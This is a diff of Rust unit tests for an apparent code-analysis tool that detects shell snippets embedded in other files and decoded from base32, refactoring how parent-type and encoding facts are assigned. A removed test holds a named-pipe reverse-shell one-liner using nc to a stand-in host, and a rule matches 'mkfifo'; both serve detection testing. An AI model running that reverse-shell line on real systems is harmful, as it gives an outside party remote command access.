@@ -1,6 +1,6 @@
 use super::*;
 
-fn quoted_origin_probe_engine() -> crate::Engine {
+fn leaf_fact_probe_engine() -> crate::Engine {
     let dir = tempfile::tempdir().unwrap();
     let path = dir.path().join("traits.yaml");
     std::fs::write(
@@ -9,15 +9,14 @@ fn quoted_origin_probe_engine() -> crate::Engine {
 defaults:
   for: [shell]
   platforms: [unix, windows]
+  crit: notable
 traits:
-  - id: test/source::origin-probe
-    desc: Origin scope regression probe
-    crit: notable
-    if:
-      type: text
-      substr: mkfifo
-    unless:
-      - id: metadata/lang/source/origin::heuristic-quoted-source
+  - id: test/source::in-python
+    desc: Snippet sits in a Python file
+    if: {type: value, path: parent.type, exact: python}
+  - id: test/source::from-base32
+    desc: Snippet was decoded from base32
+    if: {type: value, path: file.encoding, exact: base32}
 "#,
     )
     .unwrap();
@@ -26,66 +25,61 @@ traits:
     ))
 }
 
-#[test]
-fn heuristic_quoted_origin_is_explicit_before_rules_not_derived_from_filename() {
-    let code = "mkfifo /tmp/f\n";
-    let engine = quoted_origin_probe_engine();
-    for path in ["actual.sh", "actual.sh##plain@0x0"] {
-        let report = UnifiedSourceAnalyzer::for_file_type(&FileType::Shell)
-            .unwrap()
-            .with_engine(engine.clone())
-            .analyze_source_as_configured(Path::new(path), code);
-        assert!(
-            report
-                .findings
-                .iter()
-                .any(|f| f.id == "test/source::origin-probe")
-        );
-        assert!(
-            !report
-                .findings
-                .iter()
-                .any(|f| f.id
-                    == crate::analyzers::embedded_code_detector::HEURISTIC_QUOTED_ORIGIN_ID)
-        );
-    }
-    let report = UnifiedSourceAnalyzer::for_file_type(&FileType::Shell)
-        .unwrap()
-        .with_engine(engine)
-        .with_heuristic_quoted_context()
-        .analyze_source_as_configured(Path::new("carrier.py##plain@0x20"), code);
-    assert!(
-        !report
-            .findings
-            .iter()
-            .any(|f| f.id == "test/source::origin-probe")
-    );
-    assert!(report.findings.iter().any(|f| f.id
-        == crate::analyzers::embedded_code_detector::HEURISTIC_QUOTED_ORIGIN_ID
-        && f.crit == crate::Criticality::Baseline));
+fn leaf_fact_ids(analyzer: &UnifiedSourceAnalyzer, path: &str) -> Vec<String> {
+    analyzer
+        .analyze_source_as_configured(Path::new(path), "mkfifo /tmp/f\n")
+        .findings
+        .iter()
+        .map(|f| f.id.to_string())
+        .collect()
 }
 
+/// A leaf's `parent.type` and `file.encoding` come from whoever made the
+/// leaf, never from how its path is spelled.
 #[test]
-fn encoded_context_clears_heuristic_quoted_origin() {
-    let engine = quoted_origin_probe_engine();
-    let code = "mkfifo /tmp/f; sh -c 'sh </tmp/f | nc example.test 4444 >/tmp/f'";
-    let report = UnifiedSourceAnalyzer::for_file_type(&FileType::Shell)
-        .unwrap()
-        .with_engine(engine)
-        .with_heuristic_quoted_context()
-        .with_encoded_context(vec!["base32".into()])
-        .analyze_source_as_configured(Path::new("carrier.py##base32@0x20"), code);
-    assert!(
-        report
-            .findings
-            .iter()
-            .any(|f| f.id == "test/source::origin-probe")
+fn leaf_facts_come_from_the_analyzer_not_the_path() {
+    let engine = leaf_fact_probe_engine();
+    let shell = || {
+        UnifiedSourceAnalyzer::for_file_type(&FileType::Shell)
+            .unwrap()
+            .with_engine(engine.clone())
+    };
+    for path in [
+        "actual.sh",
+        "carrier.py##shell@0x0",
+        "carrier.py##base32@0x0",
+    ] {
+        let ids = leaf_fact_ids(&shell(), path);
+        assert!(
+            !ids.iter().any(|id| id.starts_with("test/source::")),
+            "{path}: {ids:?}"
+        );
+    }
+
+    let quoted = leaf_fact_ids(
+        &shell().with_parent(FileType::Python, None),
+        "carrier.py##shell@0x20",
     );
     assert!(
-        !report
-            .findings
-            .iter()
-            .any(|f| f.id == crate::analyzers::embedded_code_detector::HEURISTIC_QUOTED_ORIGIN_ID)
+        quoted.iter().any(|id| id == "test/source::in-python"),
+        "{quoted:?}"
+    );
+    assert!(
+        !quoted.iter().any(|id| id == "test/source::from-base32"),
+        "{quoted:?}"
+    );
+
+    let decoded = leaf_fact_ids(
+        &shell().with_parent(FileType::Python, Some(vec!["base32".into()])),
+        "carrier.py##base32@0x20",
+    );
+    assert!(
+        decoded.iter().any(|id| id == "test/source::in-python"),
+        "{decoded:?}"
+    );
+    assert!(
+        decoded.iter().any(|id| id == "test/source::from-base32"),
+        "{decoded:?}"
     );
 }
 
@@ -212,10 +206,8 @@ fn source_retains_predecoded_base32_and_base85_evidence() {
             Path::new("sample.js"),
             "const data = 'recorded decoder input';",
             &[extracted],
-            &[],
             None,
             false,
-            None,
             None,
             None,
         );
@@ -1056,7 +1048,7 @@ fn python_encoded_command_yields_a_shell_layer_with_exact_hash() {
         Some(["base32".to_owned()].as_slice())
     );
     assert!(child.path.contains(&format!(
-        "@{}",
+        "@{:#x}",
         source.find(&format!("'{PY_PAYLOAD}'")).unwrap()
     )));
 }
@@ -1077,7 +1069,7 @@ fn edge_js_csharp_body_becomes_a_csharp_view() {
     let view = report
         .files
         .iter()
-        .find(|f| f.path.ends_with(&format!("##csharp@{offset}")))
+        .find(|f| f.path.ends_with(&format!("##csharp@{offset:#x}")))
         .expect("C# view");
     assert_eq!(view.file_type, "csharp");
 }
